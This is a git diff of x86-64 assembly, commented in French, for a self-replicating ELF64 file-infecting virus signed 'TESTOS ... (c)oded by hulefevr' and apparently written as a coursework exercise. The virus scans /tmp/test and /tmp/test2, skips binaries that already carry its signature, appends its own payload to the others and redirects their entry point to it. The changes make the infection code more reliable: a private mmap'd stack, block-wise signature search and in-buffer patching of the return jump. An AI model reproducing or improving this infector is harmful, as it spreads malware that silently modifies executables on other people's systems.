@@ -98,6 +98,9 @@ hello_msg_fsociety_len equ $ - hello_msg_fsociety
 packed_msg db "[PACKED] ", 0
 packed_msg_len equ $ - packed_msg
 
+already_infected_msg db "[ALREADY INFECTED - SKIPPED] ", 0
+already_infected_msg_len equ $ - already_infected_msg
+
 ; Structure pour stocker le payload compressé
 packer_magic db "PACK"
 packer_magic_len equ $ - packer_magic
@@ -117,7 +120,7 @@ global _start
 viral_payload_start:
 
 viral_entry:
-	; Sauvegarder tous les registres
+	; Sauvegarder tous les registres sur la pile originale
 	push rax
 	push rbx
 	push rcx
@@ -135,38 +138,68 @@ viral_entry:
 	push r15
 	pushfq
 	
-	; Aligner la pile sur 16 bytes pour les appels de fonction
-	; 16 push * 8 = 128 bytes, pile déjà alignée
-	; Mais call va faire un push supplémentaire, donc on doit ajuster
-	sub rsp, 8
+	; ÉTAPE 1: Allouer une pile séparée avec mmap pour éviter la corruption
+	; mmap(NULL, 65536, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANONYMOUS, -1, 0)
+	mov rax, SYS_mmap           ; syscall mmap = 9
+	xor rdi, rdi                ; addr = NULL (le kernel choisit l'adresse)
+	mov rsi, 65536              ; length = 64KB (largement suffisant pour notre pile)
+	mov rdx, 0x3                ; prot = PROT_READ | PROT_WRITE
+	mov r10, 0x22               ; flags = MAP_PRIVATE | MAP_ANONYMOUS
+	mov r8, -1                  ; fd = -1 (pas de fichier)
+	xor r9, r9                  ; offset = 0
+	syscall
+	
+	; Vérifier si mmap a réussi
+	cmp rax, 0
+	jl .skip_infection          ; Si erreur (rax < 0), sauter l'infection
+	
+	; Sauvegarder les pointeurs critiques
+	; r14 = adresse de base de la mmap (pour munmap plus tard)
+	; r15 = pile originale (pour revenir après)
+	mov r14, rax                ; r14 = adresse mmap
+	mov r15, rsp                ; r15 = pile originale (avec registres sauvegardés)
+	
+	; Basculer vers la nouvelle pile
+	; Les piles x86-64 grandissent vers le bas, donc on pointe vers le haut
+	add rax, 65536              ; rax = sommet de la pile allouée
+	mov rsp, rax                ; Basculer vers notre nouvelle pile
 	
 	; ÉTAPE 2: Calculer l'adresse de base du code viral (technique PIC)
-	; Problème: Notre code peut être chargé à n'importe quelle adresse en mémoire
-	; Solution: Utiliser call/pop pour obtenir RIP (instruction pointer)
-	call .get_base           ; Push l'adresse de retour (= adresse de .get_base)
+	call .get_base              ; Push l'adresse de retour
 .get_base:
-	pop rbp                  ; rbp = adresse absolue de .get_base en mémoire
-	sub rbp, (.get_base - viral_entry)  ; rbp = adresse de viral_entry
-	; Maintenant rbp pointe vers le début de notre code viral en mémoire
-	; Toutes les références seront relatives à rbp : [rbp + offset]
+	pop rbp                     ; rbp = adresse de .get_base
+	sub rbp, (.get_base - viral_entry)  ; rbp = adresse de viral_entry en mémoire
 	
 	; ÉTAPE 3: Lancer l'infection des répertoires cibles
-	; On utilise des adresses calculées relativement à rbp (PIC)
+	; On est maintenant sur notre propre pile, isolés du programme hôte
 	
 	; Infecter /tmp/test
-	lea rdi, [rbp + (viral_path1 - viral_entry)]  ; rdi = pointeur vers "/tmp/test"
-	lea rax, [rbp + (viral_process_dir - viral_entry)]  ; rax = adresse de viral_process_dir
-	call rax                 ; Appel position-indépendant (pas d'adresse fixe)
+	lea rdi, [rbp + (viral_path1 - viral_entry)]
+	lea rax, [rbp + (viral_process_dir - viral_entry)]
+	call rax
 	
-	; Infecter /tmp/test2 (deuxième cible)
-	lea rdi, [rbp + (viral_path2 - viral_entry)]  ; rdi = pointeur vers "/tmp/test2"
-	lea rax, [rbp + (viral_process_dir - viral_entry)]  ; rax = adresse de viral_process_dir
-	call rax                 ; Scanne et infecte ce répertoire aussi
+	; Infecter /tmp/test2
+	lea rdi, [rbp + (viral_path2 - viral_entry)]
+	lea rax, [rbp + (viral_process_dir - viral_entry)]
+	call rax
 	
-	; Restaurer l'alignement
-	add rsp, 8
+	; ÉTAPE 4: Restaurer la pile originale
+	mov rsp, r15                ; Revenir à la pile originale
 	
-	; Restaurer les registres
+	; ÉTAPE 5: Libérer la pile allouée avec munmap
+	mov rax, SYS_munmap         ; syscall munmap = 11
+	mov rdi, r14                ; addr = adresse de base de la mmap
+	mov rsi, 65536              ; length = 64KB
+	syscall
+	
+	jmp .restore_and_jump       ; Sauter à la restauration des registres
+	
+.skip_infection:
+	; Si mmap a échoué, on saute directement à la restauration
+	; (rsp pointe toujours vers la pile originale avec les registres sauvegardés)
+	
+.restore_and_jump:
+	; Restaurer tous les registres depuis la pile originale
 	popfq
 	pop r15
 	pop r14
@@ -194,7 +227,6 @@ viral_entry:
 ; ----------------------------------------
 viral_path1: db "/tmp/test", 0   ; Premier répertoire cible
 viral_path2: db "/tmp/test2", 0  ; Deuxième répertoire cible
-viral_sig: db "TESTOS version 1.0 (c)oded by hulefevr", 0xA  ; Signature d'infection
 
 ; ========================================
 ; viral_process_dir - Scanner et infecter un répertoire
@@ -291,7 +323,6 @@ viral_process_dir:
 	pop r14
 	pop r13
 	pop r12
-	pop r12
 	ret                     ; Retourner à l'appelant
 
 ; ========================================
@@ -370,8 +401,8 @@ viral_process_file:
 	jne .vfile_close        ; Si pas 64-bit, ignorer (on ne gère que ELF64)
 	
 	; ÉTAPE 4: Vérifier si le fichier est déjà infecté
-	; Méthode: chercher la signature "TESTOS" dans les premiers 8KB du fichier
-	; Si la signature existe, le fichier a déjà été infecté -> on ne réinfecte pas
+	; Méthode: chercher la chaîne unique "(c)oded by hulefevr" dans le fichier
+	; On lit le fichier par blocs de 8KB jusqu'à trouver la signature ou EOF
 	
 	; Revenir au début du fichier
 	mov rax, SYS_lseek      ; syscall lseek = 8
@@ -380,33 +411,69 @@ viral_process_file:
 	mov rdx, SEEK_SET       ; rdx = SEEK_SET (positionnement absolu)
 	syscall
 	
-	; Lire 8KB depuis le début du fichier
+	; r10 sera utilisé comme compteur d'offset
+	xor r10, r10            ; r10 = 0
+
+; Boucle de lecture par blocs
+.vfile_read_block:
 	mov rax, SYS_read       ; syscall read = 0
 	mov rdi, r12            ; rdi = fd
 	mov rsi, r14            ; rsi = buffer (r14 = 8192 bytes disponibles)
 	mov rdx, 8192           ; rdx = lire 8KB maximum
 	syscall
 	
-	; Chercher la chaîne "TESTOS" byte par byte dans ce buffer
+	cmp rax, 0              ; EOF ou erreur?
+	jle .vfile_do_infect    ; Oui -> signature non trouvée, on peut infecter
+	
+	cmp rax, 19             ; Assez de bytes pour chercher?
+	jl .vfile_do_infect     ; Non, fichier trop petit
+	
+	; Chercher la chaîne "(c)oded by hulefevr" byte par byte dans ce bloc
 	mov rcx, rax            ; rcx = nombre de bytes effectivement lus
-	sub rcx, 6              ; Soustraire la longueur de "TESTOS" (6 chars)
-	jle .vfile_do_infect    ; Si fichier trop petit (< 6 bytes), sûrement pas infecté
+	sub rcx, 18             ; Soustraire la longueur -1 (19-1=18)
+	jle .vfile_read_next_block ; Bloc trop petit pour contenir la signature
 	mov rdi, r14            ; rdi = pointeur de recherche (début du buffer)
 	
-; Boucle de recherche de signature
+; Boucle de recherche de signature dans le bloc courant
 .vfile_check_sig:
-	; Comparer les 6 caractères un par un
-	cmp byte [rdi], 'T'     ; 1er caractère
+	; Comparer les 19 caractères "(c)oded by hulefevr"
+	cmp byte [rdi], '('
 	jne .vfile_check_next
-	cmp byte [rdi+1], 'E'   ; 2ème caractère
+	cmp byte [rdi+1], 'c'
 	jne .vfile_check_next
-	cmp byte [rdi+2], 'S'   ; 3ème caractère
+	cmp byte [rdi+2], ')'
 	jne .vfile_check_next
-	cmp byte [rdi+3], 'T'   ; 4ème caractère
+	cmp byte [rdi+3], 'o'
 	jne .vfile_check_next
-	cmp byte [rdi+4], 'O'   ; 5ème caractère
+	cmp byte [rdi+4], 'd'
 	jne .vfile_check_next
-	cmp byte [rdi+5], 'S'   ; 6ème caractère
+	cmp byte [rdi+5], 'e'
+	jne .vfile_check_next
+	cmp byte [rdi+6], 'd'
+	jne .vfile_check_next
+	cmp byte [rdi+7], ' '
+	jne .vfile_check_next
+	cmp byte [rdi+8], 'b'
+	jne .vfile_check_next
+	cmp byte [rdi+9], 'y'
+	jne .vfile_check_next
+	cmp byte [rdi+10], ' '
+	jne .vfile_check_next
+	cmp byte [rdi+11], 'h'
+	jne .vfile_check_next
+	cmp byte [rdi+12], 'u'
+	jne .vfile_check_next
+	cmp byte [rdi+13], 'l'
+	jne .vfile_check_next
+	cmp byte [rdi+14], 'e'
+	jne .vfile_check_next
+	cmp byte [rdi+15], 'f'
+	jne .vfile_check_next
+	cmp byte [rdi+16], 'e'
+	jne .vfile_check_next
+	cmp byte [rdi+17], 'v'
+	jne .vfile_check_next
+	cmp byte [rdi+18], 'r'
 	jne .vfile_check_next
 	
 	; Si on arrive ici, tous les caractères matchent = signature trouvée!
@@ -418,16 +485,23 @@ viral_process_file:
 	inc rdi                 ; Avancer d'un byte
 	dec rcx                 ; Décrémenter le compteur
 	jnz .vfile_check_sig    ; Continuer si pas fini
+
+.vfile_read_next_block:
+	; Vérifier si on a dépassé la limite de 128KB
+	add r10, 8192
+	cmp r10, 131072         ; 128KB
+	jge .vfile_do_infect    ; Limite atteinte, considérer comme non infecté
+	jmp .vfile_read_block   ; Lire le bloc suivant
 	
 ; Si on arrive ici, signature non trouvée -> fichier sain, on peut infecter!
 .vfile_do_infect:
-	; ÉTAPE 5: Relire l'en-tête ELF (le buffer a été réutilisé pour la signature)
+	; ÉTAPE 5: Lire l'en-tête ELF
 	mov rax, SYS_lseek      ; Revenir au début
 	mov rdi, r12            ; rdi = fd
 	xor rsi, rsi            ; rsi = 0 (offset = début du fichier)
 	mov rdx, SEEK_SET       ; rdx = SEEK_SET (positionnement absolu)
 	syscall
-	; Lire à nouveau l'en-tête ELF dans r15
+	; Lire l'en-tête ELF dans r15
 	mov rax, SYS_read       ; syscall read = 0
 	mov rdi, r12            ; rdi = fd
 	mov rsi, r15            ; rsi = buffer en-tête ELF
@@ -531,49 +605,47 @@ viral_process_file:
 	mov rdx, SEEK_SET
 	syscall
 	
-	; Écrire le payload viral (auto-copie)
+	; IMPORTANT: On ne peut PAS écrire directement depuis rbp car le payload
+	; en mémoire contient déjà un jump patché (de l'infection précédente).
+	; On doit copier le payload dans un buffer, patcher le jump, puis écrire.
+	
+	; Calculer la taille du payload
+	pop rdx                     ; rdx = viral_size (on le pop maintenant)
+	pop r10                     ; r10 = nouvelle entry vaddr
+	pop rax                     ; rax = ancien filesz
+	
+	; Copier le payload viral dans le buffer (partie haute de r14)
+	; r14 pointe vers un buffer de 8KB, on utilise la 2ème moitié
+	push rsi                    ; Sauver rsi
+	push rdi                    ; Sauver rdi
+	push rcx                    ; Sauver rcx
+	
+	mov rsi, rbp                ; Source = viral_entry en mémoire
+	lea rdi, [r14 + 4096]       ; Destination = 2ème moitié du buffer (4KB offset)
+	mov rcx, rdx                ; Taille = viral_size
+	rep movsb                   ; Copier byte par byte
+	
+	pop rcx                     ; Restaurer rcx
+	pop rdi                     ; Restaurer rdi
+	pop rsi                     ; Restaurer rsi
+	
+	; Calculer et patcher l'offset du jump dans le BUFFER
+	mov rax, r13                ; rax = original entry
+	sub rax, r10                ; rax = entry_original - nouvelle_entry
+	sub rax, (viral_entry.jmp_to_original - viral_entry + 5)
+	; Écrire l'offset dans le buffer
+	mov [r14 + 4096 + (viral_entry.jmp_to_original - viral_entry + 1)], eax
+	
+	; Écrire le payload patchéé depuis le buffer
 	mov rax, SYS_write
 	mov rdi, r12
-	mov rsi, rbp                ; rbp = adresse du viral_entry
-	pop rdx                     ; rdx = viral_size
-	push rdx
+	lea rsi, [r14 + 4096]       ; Source = buffer avec payload patchéé
+	; rdx contient déjà viral_size
 	syscall
-	
-	; Patcher le jmp final dans le fichier infecté
-	pop r11                     ; r11 = viral_size
-	pop r10                     ; r10 = nouvelle entry vaddr
-	pop rax                     ; rax = ancien filesz (inutilisé)
-	
-	; Calculer offset: original_entry - (new_entry + offset_du_jmp + 5)
-	mov rax, r13                ; original entry
-	sub rax, r10                ; - nouvelle entry
-	sub rax, (viral_entry.jmp_to_original - viral_entry + 5)
-	push rax                    ; sauver offset calculé
-	
-	; Positionner au jmp dans le fichier
-	mov rax, SYS_lseek
-	mov rdi, r12
-	mov rsi, rbx
-	add rsi, (viral_entry.jmp_to_original - viral_entry + 1)
-	mov rdx, SEEK_SET
-	syscall
-	
-	; ÉTAPE 10: Écrire l'offset du jump dans le payload viral injecté
-	; Cet offset permet au code viral de retourner au programme original
-	pop rax                     ; Récupérer l'offset calculé depuis la pile
-	sub rsp, 8                  ; Allouer 8 bytes sur la pile (alignement)
-	mov [rsp], eax              ; Stocker les 32 bits de l'offset (partie basse de rax)
-	mov rax, SYS_write          ; syscall write = 1
-	mov rdi, r12                ; rdi = fd du fichier
-	mov rsi, rsp                ; rsi = adresse de l'offset (sur la pile)
-	mov rdx, 4                  ; rdx = 4 bytes (taille d'un offset relatif 32-bit)
-	syscall                     ; Écrire l'offset dans le fichier
-	add rsp, 8                  ; Libérer l'espace alloué sur la pile
 	
 	; ÉTAPE 11: Modifier l'entry point dans l'en-tête ELF
-	; C'est la modification finale qui fait pointer le programme vers notre code viral
+	; r10 contient déjà la nouvelle_entry vaddr
 	mov [r15 + 24], r10         ; e_entry (offset 0x18) = nouvelle_entry (r10)
-	                            ; Maintenant le programme démarrera par notre code viral!
 	
 	; Revenir au début du fichier pour écrire l'en-tête modifié
 	mov rax, SYS_lseek          ; syscall lseek = 8
@@ -609,8 +681,12 @@ viral_process_file:
 ; ========================================
 ; FIN DU PAYLOAD VIRAL
 ; ========================================
+; Signature d'infection (doit être les 40 derniers bytes du payload)
+; Utilisée pour vérifier si un fichier est déjà infecté
+viral_sig: db "TESTOS version 1.0 (c)oded by hulefevr", 0xA  ; 40 bytes
+
 ; Tout le code entre viral_payload_start et viral_payload_end sera copié
-; dans les fichiers infectés. C'est exactement 907 bytes (0x38b).
+; dans les fichiers infectés.
 viral_payload_end:
 viral_payload_size equ viral_payload_end - viral_payload_start
 
@@ -996,47 +1072,110 @@ ft_process_file:
 	mov r12, rax                ; r12 = fd_rw (file descriptor en R/W)
 
 	; ÉTAPE 7: Vérifier si le fichier est déjà infecté
-	; Méthode: chercher la signature à la fin du fichier
-	; (cette méthode est différente de celle du payload viral qui cherche dans les 8KB)
+	; Méthode: chercher la chaîne unique "(c)oded by hulefevr" dans le fichier
+	; On lit le fichier par blocs de 8KB jusqu'à trouver la signature ou EOF
 	
-	; Se positionner à sig_msg_len bytes avant la fin du fichier
+	; Revenir au début du fichier
 	mov rax, SYS_lseek          ; syscall lseek = 8
 	mov rdi, r12                ; rdi = fd
-	mov rsi, -sig_msg_len       ; rsi = offset négatif (depuis la fin)
-	mov rdx, SEEK_END           ; rdx = SEEK_END (depuis la fin du fichier)
+	xor rsi, rsi                ; rsi = 0 (début)
+	mov rdx, SEEK_SET           ; rdx = SEEK_SET
 	syscall
 
-	cmp rax, 0                  ; Vérifier si le seek a réussi
-	jl .do_infect               ; Si erreur, considérer comme non infecté
+	; Boucle de lecture par blocs
+	mov r14, 0                  ; r14 = offset de lecture courant
 
-	; Lire sig_msg_len bytes (40 bytes = longueur de la signature)
+.read_block_loop:
+	; Lire un bloc de 8KB
 	mov rax, SYS_read           ; syscall read = 0
 	mov rdi, r12                ; rdi = fd
-	mov rsi, elf_hdr            ; rsi = buffer (on réutilise elf_hdr)
-	mov rdx, sig_msg_len        ; rdx = taille de la signature
+	mov rsi, compressed_buf     ; rsi = buffer de 8KB
+	mov rdx, 8192               ; rdx = lire 8KB max
 	syscall
 
-	cmp rax, sig_msg_len        ; A-t-on lu exactement sig_msg_len bytes ?
-	jne .do_infect              ; Si non, traiter comme non infecté
+	cmp rax, 0                  ; EOF atteint?
+	jle .do_infect              ; Oui -> signature non trouvée
 
-	; Comparer byte par byte avec la signature
-	mov rsi, elf_hdr            ; rsi = ce qu'on a lu
-	mov rdi, sig_msg            ; rdi = signature de référence
-	mov rcx, sig_msg_len        ; rcx = nombre de bytes à comparer
-.compare_sig_loop:
-	cmp rcx, 0                  ; Tous les bytes comparés ?
-	je .already_infected        ; Si oui et tous égaux, fichier déjà infecté!
-	mov al, [rdi]               ; Lire byte de la signature de référence
-	mov bl, [rsi]               ; Lire byte lu du fichier
-	cmp al, bl                  ; Sont-ils identiques ?
-	jne .do_infect              ; Si différents, pas infecté -> on peut infecter
-	inc rdi                     ; Avancer dans la signature
-	inc rsi                     ; Avancer dans les données lues
-	dec rcx                     ; Décrémenter le compteur
-	jmp .compare_sig_loop       ; Continuer
+	; Chercher "(c)oded by hulefevr" dans ce bloc
+	mov rcx, rax                ; rcx = bytes lus dans ce bloc
+	cmp rcx, 19                 ; Au moins 19 bytes?
+	jl .do_infect               ; Non, fichier trop petit
+	
+	sub rcx, 18                 ; rcx = positions possibles dans ce bloc
+	mov rsi, compressed_buf     ; rsi = début du bloc
+
+.check_block_loop:
+	; Comparer les 19 caractères
+	cmp byte [rsi], '('
+	jne .check_block_next
+	cmp byte [rsi+1], 'c'
+	jne .check_block_next
+	cmp byte [rsi+2], ')'
+	jne .check_block_next
+	cmp byte [rsi+3], 'o'
+	jne .check_block_next
+	cmp byte [rsi+4], 'd'
+	jne .check_block_next
+	cmp byte [rsi+5], 'e'
+	jne .check_block_next
+	cmp byte [rsi+6], 'd'
+	jne .check_block_next
+	cmp byte [rsi+7], ' '
+	jne .check_block_next
+	cmp byte [rsi+8], 'b'
+	jne .check_block_next
+	cmp byte [rsi+9], 'y'
+	jne .check_block_next
+	cmp byte [rsi+10], ' '
+	jne .check_block_next
+	cmp byte [rsi+11], 'h'
+	jne .check_block_next
+	cmp byte [rsi+12], 'u'
+	jne .check_block_next
+	cmp byte [rsi+13], 'l'
+	jne .check_block_next
+	cmp byte [rsi+14], 'e'
+	jne .check_block_next
+	cmp byte [rsi+15], 'f'
+	jne .check_block_next
+	cmp byte [rsi+16], 'e'
+	jne .check_block_next
+	cmp byte [rsi+17], 'v'
+	jne .check_block_next
+	cmp byte [rsi+18], 'r'
+	jne .check_block_next
+	
+	; Signature trouvée! Fichier déjà infecté
+	jmp .already_infected
+
+.check_block_next:
+	inc rsi
+	dec rcx
+	jnz .check_block_loop
+
+	; Signature non trouvée dans ce bloc, lire le bloc suivant
+	; Mais d'abord, vérifier qu'on n'a pas lu trop de blocs (limite à 128KB)
+	add r14, 8192
+	cmp r14, 131072             ; 128KB = 131072 bytes
+	jge .do_infect              ; Limite atteinte, considérer comme non infecté
+	jmp .read_block_loop        ; Lire le bloc suivant
 
 .already_infected:
 	; Le fichier est déjà infecté, ne rien faire
+	mov rdi, 1
+	mov rsi, already_infected_msg
+	mov rdx, already_infected_msg_len
+	call ft_putstr
+	
+	mov rdi, 1
+	mov rsi, pathbuf
+	mov rdx, r13
+	call ft_putstr
+	
+	mov rdi, 1
+	mov rsi, nl
+	mov rdx, 1
+	call ft_putstr
 	jmp .close_fd_rw            ; Fermer et sortir
 
 .do_infect:
